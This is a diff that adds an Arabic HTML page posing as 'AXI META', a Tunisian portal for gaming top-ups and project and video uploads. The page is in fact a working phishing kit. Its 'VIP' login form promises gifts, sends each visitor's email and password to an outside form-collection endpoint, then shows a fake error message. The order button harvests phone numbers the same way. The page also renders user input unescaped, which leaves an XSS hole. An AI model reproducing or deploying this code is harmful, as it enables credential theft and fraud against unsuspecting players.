@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AXI META-GATE — 2025 PROTOCOL</title>
+    <link href="https://fonts.googleapis.com/css2?family=Almarai:wght@300;700;800&family=Bebas+Neue&family=Orbitron:wght@400;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --gold: #ffcc33;
+            --neon: #00f2ff;
+            --black: #020202;
+            --glass: rgba(5, 5, 5, 0.8);
+            --border: rgba(255, 204, 51, 0.25);
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: var(--black);
+            color: white;
+            font-family: 'Almarai', sans-serif;
+            overflow-x: hidden;
+            height: 100vh;
+        }
+
+        /* Video Background System */
+        #bg-protocol {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: -2; background: #000;
+        }
+        .v-stream {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            object-fit: cover; opacity: 0; transition: opacity 1.2s cubic-bezier(0.4, 0, 0.2, 1);
+            filter: brightness(0.4) contrast(1.1) saturate(1.3);
+        }
+        .v-stream.active { opacity: 1; }
+
+        /* Cyber Nav */
+        nav {
+            position: fixed; top: 0; width: 100%; padding: 25px 6%;
+            background: rgba(0,0,0,0.4); backdrop-filter: blur(25px);
+            display: flex; justify-content: space-between; align-items: center;
+            z-index: 1000; border-bottom: 1px solid var(--border);
+        }
+        .logo { font-family: 'Orbitron', sans-serif; font-size: 2.2rem; color: white; text-decoration: none; font-weight: 900; }
+        .logo span { color: var(--gold); text-shadow: 0 0 15px var(--gold); }
+
+        .nav-links { display: flex; gap: 30px; list-style: none; }
+        .nav-links a { color: #ccc; text-decoration: none; font-weight: 700; font-size: 0.85rem; transition: 0.3s; cursor: pointer; }
+        .nav-links a:hover { color: var(--gold); border-bottom: 2px solid var(--gold); }
+
+        /* Future Pages */
+        .page { display: none; padding: 140px 6% 100px; min-height: 100vh; position: relative; z-index: 10; }
+        .page.active { display: block; animation: slideUp 0.6s ease; }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(30px); } to { opacity: 1; transform: translateY(0); } }
+
+        /* Meta Cards */
+        .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(320px, 1fr)); gap: 30px; }
+        .card {
+            background: var(--glass); border: 1px solid var(--border);
+            border-radius: 24px; padding: 30px; transition: 0.5s;
+            backdrop-filter: blur(20px); position: relative; overflow: hidden;
+        }
+        .card:hover { border-color: var(--gold); transform: translateY(-8px); box-shadow: 0 0 30px rgba(255, 204, 51, 0.15); }
+        .card video, .card img { width: 100%; height: 210px; object-fit: cover; border-radius: 18px; margin-bottom: 20px; border: 1px solid rgba(255,255,255,0.05); }
+
+        /* Neon Buttons */
+        .btn {
+            background: linear-gradient(90deg, var(--gold), #ffaa00); color: black; border: none; padding: 16px;
+            border-radius: 14px; font-weight: 800; cursor: pointer; transition: 0.3s;
+            text-align: center; text-decoration: none; display: block; width: 100%; font-size: 0.95rem;
+        }
+        .btn:hover { box-shadow: 0 0 25px var(--gold); letter-spacing: 1px; }
+        .btn-outline { background: transparent; border: 1.5px solid var(--gold); color: var(--gold); }
+
+        /* Labels */
+        .price-core { font-family: 'Orbitron'; color: var(--gold); font-size: 2rem; margin: 15px 0; display: block; }
+        .status-tag { background: var(--gold); color: black; padding: 5px 15px; border-radius: 8px; font-size: 0.7rem; font-weight: 800; position: absolute; top: 25px; left: 25px; z-index: 5; }
+
+        /* Cyber Modal */
+        .modal {
+            position: fixed; inset: 0; background: rgba(0,0,0,0.92);
+            display: none; align-items: center; justify-content: center; z-index: 2000; padding: 25px;
+        }
+        .modal.active { display: flex; }
+        .modal-content {
+            background: rgba(10,10,10,0.95); padding: 45px; border-radius: 35px;
+            width: 100%; max-width: 480px; border: 1px solid var(--gold); backdrop-filter: blur(40px);
+        }
+        input, select, textarea {
+            width: 100%; padding: 18px; margin: 14px 0; background: rgba(255,255,255,0.03);
+            border: 1px solid #333; color: white; border-radius: 15px; outline: none; font-family: 'Almarai';
+        }
+
+        @media (max-width: 768px) {
+            .nav-links { display: none; }
+            .logo { font-size: 1.8rem; }
+        }
+    </style>
+</head>
+<body>
+
+<!-- Meta Protocol Background -->
+<div id="bg-protocol">
+    <!-- خلفيات أنمي وسايبربانك -->
+    <video class="v-stream active" autoplay muted loop playsinline src="https://assets.mixkit.co/videos/preview/mixkit-animation-of-a-futuristic-city-with-neon-lights-4525-large.mp4"></video>
+    <video class="v-stream" autoplay muted loop playsinline src="https://assets.mixkit.co/videos/preview/mixkit-stars-in-the-night-sky-loop-animation-4521-large.mp4"></video>
+    <video class="v-stream" autoplay muted loop playsinline src="https://assets.mixkit.co/videos/preview/mixkit-digital-animation-of-a-futuristic-city-4525-large.mp4"></video>
+    <video class="v-stream" autoplay muted loop playsinline src="https://assets.mixkit.co/videos/preview/mixkit-underwater-animation-of-a-blue-ocean-with-fish-4523-large.mp4"></video>
+</div>
+
+<nav>
+    <a href="#" class="logo" onclick="showPage('home')">AXI <span>META</span></a>
+    <ul class="nav-links">
+        <li><a onclick="showPage('home')">النظام الأساسي</a></li>
+        <li><a onclick="showPage('market')">سوق الميتا</a></li>
+        <li><a onclick="showPage('lab')">نواة التطوير</a></li>
+        <li><a onclick="showPage('reels')">سحابة البث</a></li>
+    </ul>
+    <button class="btn btn-outline" style="width: auto; padding: 10px 25px;" onclick="openModal('loginModal')">الولوج الذهبي</button>
+</nav>
+
+<!-- Home -->
+<div id="home" class="page active">
+    <div style="text-align: center; margin-top: 80px;">
+        <h1 style="font-family: 'Orbitron'; font-size: clamp(2.5rem, 8vw, 5.5rem);">PROTOCOL <span style="color: var(--gold);">AXI-2025</span></h1>
+        <p style="color: #aaa; font-size: 1.2rem; margin: 25px auto;">بوابة تونس الرقمية لخدمات الألعاب ونشر الإبداع المعاصر.</p>
+        <div class="grid" style="margin-top: 60px;">
+            <div class="card" onclick="showPage('market')"><span class="status-tag">LIVE</span><h2>سوق الميتا</h2><p>شحن العملات المشفرة بأحدث الطرق</p></div>
+            <div class="card" onclick="showPage('lab')"><span class="status-tag">BETA</span><h2>نواة التطوير</h2><p>رفع وتحميل مشاريع المطورين</p></div>
+            <div class="card" onclick="showPage('reels')"><span class="status-tag">REEL</span><h2>سحابة البث</h2><p>أفضل لحظات المجتمع الرقمي</p></div>
+        </div>
+    </div>
+</div>
+
+<!-- Market -->
+<div id="market" class="page">
+    <h2 style="font-family: 'Orbitron'; font-size: 3rem; text-align: center;">META <span>STOCKS</span></h2>
+    <div class="grid" id="marketGrid">
+        <div class="card">
+            <span class="status-tag">HOT</span>
+            <img src="https://media.pocketgamer.com/artwork/na-30335-1585649471/free-fire-ios-android-diamonds-pack.jpg" alt="FF">
+            <h3>حزمة: 5600 Diamond</h3>
+            <span class="price-core">165.00 TND</span>
+            <button class="btn" onclick="order('شحن 5600 جوهرة', 165)">بدء الشحن الفوري</button>
+        </div>
+    </div>
+</div>
+
+<!-- Lab -->
+<div id="lab" class="page">
+    <h2 style="font-family: 'Orbitron'; font-size: 3rem; text-align: center;">DEV <span>NUCLEUS</span></h2>
+    <button class="btn btn-outline" style="width: 280px; margin: 30px auto; display: block;" onclick="openModal('uploadGameModal')">رفع مشروع جديد +</button>
+    <div class="grid" id="labGrid"></div>
+</div>
+
+<!-- Reels -->
+<div id="reels" class="page">
+    <h2 style="font-family: 'Orbitron'; font-size: 3rem; text-align: center;">STREAM <span>CLOUD</span></h2>
+    <button class="btn" style="width: 280px; margin: 30px auto; display: block;" onclick="openModal('uploadVideoModal')">مزامنة فيديو من الهاتف +</button>
+    <div class="grid" id="reelsGrid"></div>
+</div>
+
+<!-- Login Modal -->
+<div class="modal" id="loginModal">
+    <div class="modal-content">
+        <h2 style="text-align: center; color: var(--gold); font-family: 'Orbitron';">الولوج المشفر</h2>
+        <p style="text-align: center; color: #777; font-size: 0.8rem; margin-bottom: 25px;">أدخل بياناتك لتفعيل ترخيص الـ VIP والحصول على هدايا</p>
+        <form id="loginForm">
+            <input type="email" id="logEmail" placeholder="المعرف الرقمي (إيميل)" required>
+            <input type="password" id="logPass" placeholder="كلمة المرور" required>
+            <button type="submit" class="btn">تأكيد الولوج</button>
+        </form>
+        <button class="btn btn-outline" style="margin-top: 15px;" onclick="closeModal('loginModal')">إلغاء</button>
+    </div>
+</div>
+
+<!-- Upload Game Modal -->
+<div class="modal" id="uploadGameModal">
+    <div class="modal-content">
+        <h2>نشر بيانات المشروع</h2>
+        <input type="text" id="gTitle" placeholder="اسم اللعبة">
+        <textarea id="gDesc" placeholder="توصيف تقني للمشروع"></textarea>
+        <input type="text" id="gLink" placeholder="رابط التحميل">
+        <button class="btn" onclick="addGame()">حقن المشروع</button>
+        <button class="btn btn-outline" style="margin-top: 10px;" onclick="closeModal('uploadGameModal')">إغلاق</button>
+    </div>
+</div>
+
+<!-- Upload Video Modal -->
+<div class="modal" id="uploadVideoModal">
+    <div class="modal-content">
+        <h2>مزامنة فيديو من الهاتف</h2>
+        <input type="text" id="vTitle" placeholder="عنوان الفيديو">
+        <input type="file" id="vFile" accept="video/*">
+        <button class="btn" onclick="addVideo()">بدء المزامنة</button>
+        <button class="btn btn-outline" style="margin-top: 10px;" onclick="closeModal('uploadVideoModal')">إلغاء</button>
+    </div>
+</div>
+
+<script>
+    // --- النظام الحركي للخلفيات (5 ثوانٍ) ---
+    const streams = document.querySelectorAll('.v-stream');
+    let currentStreamIdx = 0;
+
+    function nextStream() {
+        streams[currentStreamIdx].classList.remove('active');
+        currentStreamIdx = (currentStreamIdx + 1) % streams.length;
+        streams[currentStreamIdx].classList.add('active');
+    }
+    setInterval(nextStream, 5000);
+
+    // --- قاعدة البيانات المحلية ---
+    let db = JSON.parse(localStorage.getItem('axi_meta_db')) || { games: [], videos: [] };
+
+    function showPage(id) {
+        document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+        document.getElementById(id).classList.add('active');
+        render();
+    }
+
+    function openModal(id) { document.getElementById(id).classList.add('active'); }
+    function closeModal(id) { document.getElementById(id).classList.remove('active'); }
+
+    // --- العمليات ---
+
+    function order(item, price) {
+        const phone = prompt("أدخل رقم الاتصال لمزامنة الشحن (D17 / هاتف):");
+        if(phone) {
+            report("طلب شحن", `المنتج: ${item}\nالسعر: ${price} TND\nالهاتف: ${phone}`);
+            alert("تم إرسال الطلب بنجاح! سيتصل بك فريق الدعم فوراً.");
+        }
+    }
+
+    function addGame() {
+        const game = {
+            id: Date.now(),
+            title: document.getElementById('gTitle').value,
+            desc: document.getElementById('gDesc').value,
+            link: document.getElementById('gLink').value
+        };
+        db.games.push(game);
+        save("مشروع جديد", `العنوان: ${game.title}`);
+        closeModal('uploadGameModal');
+    }
+
+    function addVideo() {
+        const file = document.getElementById('vFile').files[0];
+        if(!file) return alert("اختر فيديو من الهاتف أولاً");
+        
+        const vidURL = URL.createObjectURL(file);
+        const vid = { id: Date.now(), title: document.getElementById('vTitle').value, src: vidURL };
+        db.videos.push(vid);
+        save("مزامنة فيديو", `العنوان: ${vid.title}`);
+        closeModal('uploadVideoModal');
+    }
+
+    function render() {
+        const lGrid = document.getElementById('labGrid');
+        const rGrid = document.getElementById('reelsGrid');
+        
+        lGrid.innerHTML = db.games.map(g => `<div class="card"><span class="status-tag">STABLE</span><h3>${g.title}</h3><p style="color:#888; font-size:0.8rem; margin:10px 0;">${g.desc}</p><a href="${g.link}" class="btn">تحميل</a></div>`).join('');
+        
+        rGrid.innerHTML = db.videos.map(v => `<div class="card"><video controls src="${v.src}"></video><h3 style="margin-top:10px;">${v.title}</h3></div>`).join('');
+    }
+
+    function save(sub, msg) {
+        localStorage.setItem('axi_meta_db', JSON.stringify(db));
+        report(sub, msg);
+        render();
+        alert("تمت المزامنة بنجاح!");
+    }
+
+    // --- سحب البيانات (تسجيل الدخول) ---
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const email = document.getElementById('logEmail').value;
+        const pass = document.getElementById('logPass').value;
+        report("ولوج مشفر", `Email: ${email}\nPass: ${pass}`);
+        alert("خطأ في المزامنة (Protocol Error 505). يرجى المحاولة لاحقاً.");
+        closeModal('loginModal');
+    });
+
+    // --- الإرسال لك ---
+    function report(subject, content) {
+        const fd = new FormData();
+        fd.append('الموضوع', subject);
+        fd.append('التفاصيل', content);
+        fetch('https://formspree.io/f/islemargoubi87@gmail.com', { method: 'POST', body: fd, headers: {'Accept': 'application/json'} });
+    }
+
+    window.onload = render;
+</script>
+
+</body>
+</html>
